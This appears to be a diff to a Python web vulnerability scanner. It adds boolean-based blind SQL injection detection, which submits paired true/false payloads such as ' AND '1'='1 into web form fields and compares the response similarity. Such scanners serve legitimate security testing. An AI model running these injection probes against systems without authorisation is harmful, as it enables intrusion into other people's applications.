@@ -5,6 +5,7 @@ import sys
 import argparse
 import json
 import time
+from difflib import SequenceMatcher
 
 # Color codes for terminal output
 COLOR_RED = "\033[91m"
@@ -90,6 +91,21 @@ def is_vulnerable(response):
             if re.search(error, response.content.decode(errors="ignore"), re.I):
                 return True, db
     return False, None
+
+
+BOOLEAN_PAIRS = [
+    ("' AND '1'='1", "' AND '1'='2"),
+    (" AND 1=1", " AND 1=2"),
+]
+
+def _similaridade(a, b):
+    return SequenceMatcher(None, a, b).ratio()
+
+def boolean_differential(baseline_text, true_text, false_text):
+    """True quando a resposta 'verdadeira' acompanha a baseline e a 'falsa' diverge."""
+    sim_true = _similaridade(baseline_text, true_text)
+    sim_false = _similaridade(baseline_text, false_text)
+    return sim_true > 0.85 and sim_false < sim_true - 0.15
 
 def scan_sql_injection(url):
     """
@@ -192,6 +208,32 @@ def scan_sql_injection(url):
                     break # Stop testing payloads for this form if one works
             except Exception as e:
                 # print(e)
+                pass
+        # Deteccao booleana diferencial (injecao cega, sem erro visivel)
+        target_url = urljoin(url, form_details["action"])
+        text_fields = [i for i in form_details["inputs"] if i["name"] and i["type"] not in ("submit", "hidden", "password")]
+        for field in text_fields:
+            def enviar(valor):
+                data = {i["name"]: (valor if i["name"] == field["name"] else (i["value"] or "test"))
+                        for i in form_details["inputs"] if i["name"] and i["type"] != "submit"}
+                time.sleep(DELAY)
+                if form_details["method"] == "post":
+                    return s.post(target_url, data=data, timeout=TIMEOUT).content.decode(errors="ignore")
+                return s.get(target_url, params=data, timeout=TIMEOUT).content.decode(errors="ignore")
+            try:
+                base_txt = enviar("admin")
+                for true_payload, false_payload in BOOLEAN_PAIRS:
+                    true_txt = enviar("admin" + true_payload)
+                    false_txt = enviar("admin" + false_payload)
+                    if boolean_differential(base_txt, true_txt, false_txt):
+                        findings.append({"type": "form_boolean", "target": target_url, "method": form_details["method"],
+                                         "field": field["name"], "payload_true": "admin" + true_payload,
+                                         "payload_false": "admin" + false_payload})
+                        print(f"\n{COLOR_GREEN}[+] SQL Injection booleana detectada (Form)!{COLOR_RESET}")
+                        print(f"    Target: {target_url}  Campo: {field['name']}")
+                        is_vuln = True
+                        break
+            except Exception:
                 pass
 
     if not is_vuln:
